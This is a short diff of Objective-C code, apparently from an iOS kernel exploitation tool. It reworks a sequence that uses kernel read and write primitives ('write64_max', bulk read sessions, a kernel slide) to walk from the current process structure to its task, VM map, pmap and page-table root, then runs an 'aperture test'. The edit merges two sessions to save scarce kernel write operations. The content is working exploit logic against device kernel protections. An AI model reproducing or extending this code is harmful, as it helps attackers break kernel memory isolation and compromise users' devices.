@@ -5082,37 +5082,11 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                 break;
             }
             [self emit:[NSString stringWithFormat:
-                @"SESSION1_PROC selfProc=%@", Hex64(selfProc)]];
+                @"HASH_PROC selfProc=%@", Hex64(selfProc)]];
 
-            // --- Skip session 1 cleanup (saves 2 write64_max) ---
-            // Reset ivars without the pointer+ack restore writes.
-            // Session 2's beginBulkRead overwrites all controls anyway.
-            _bulkReadSessionActive = NO;
-            _bulkReadAckReady = NO;
-            _bulkReadPointerUncertain = NO;
-            _bulkReadAckPointerUncertain = NO;
-            if (_bulkReadBufferedLogging) {
-                _bulkReadBufferedLogging = NO;
-                [_transport endBufferedJournal];
-            }
-            bulkActive = NO;
-            [self emit:@"SESSION1_END skip cleanup (save 2 ops), 10s cooldown"];
-            usleep(10000000);
-
-            {
-                NSError *bulkErr2 = nil;
-                if ([self beginBulkReadSessionWithError:&bulkErr2]) {
-                    bulkActive = YES;
-                    [self emit:@"SESSION2_BEGIN bulk read session 2 active"];
-                } else {
-                    failure = [NSString stringWithFormat:
-                        @"session 2 KBULK begin failed: %@",
-                        bulkErr2.localizedDescription ?: @"unknown"];
-                    break;
-                }
-            }
-
-            // --- SESSION 2: pmap walk + aperture test ---
+            // --- Continue in SAME session: pmap walk + aperture test ---
+            // Single session saves 5 write64_max (no second beginBulkRead).
+            // Total: 13 begin + 4 hash + 5 pmap + 1 aperture = 23 ops.
             uint64_t procRO = 0, task = 0, map = 0, pmap = 0;
             uint64_t rootVA = 0, rootPA = 0;
             if (!readPointer(selfProc + 0x18, &procRO,
@@ -5125,7 +5099,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                           @"app physical page-table root")) break;
             rootVA = SocketPreflightPointer(rootVA);
             [self emit:[NSString stringWithFormat:
-                @"SESSION2_PMAP procRO=%@ task=%@ map=%@ pmap=%@ rootVA=%@ rootPA=%@",
+                @"PMAP procRO=%@ task=%@ map=%@ pmap=%@ rootVA=%@ rootPA=%@",
                 Hex64(procRO), Hex64(task), Hex64(map),
                 Hex64(pmap), Hex64(rootVA), Hex64(rootPA)]];
             if (!IsSocketPreflightPointer(rootVA) || !rootPA ||
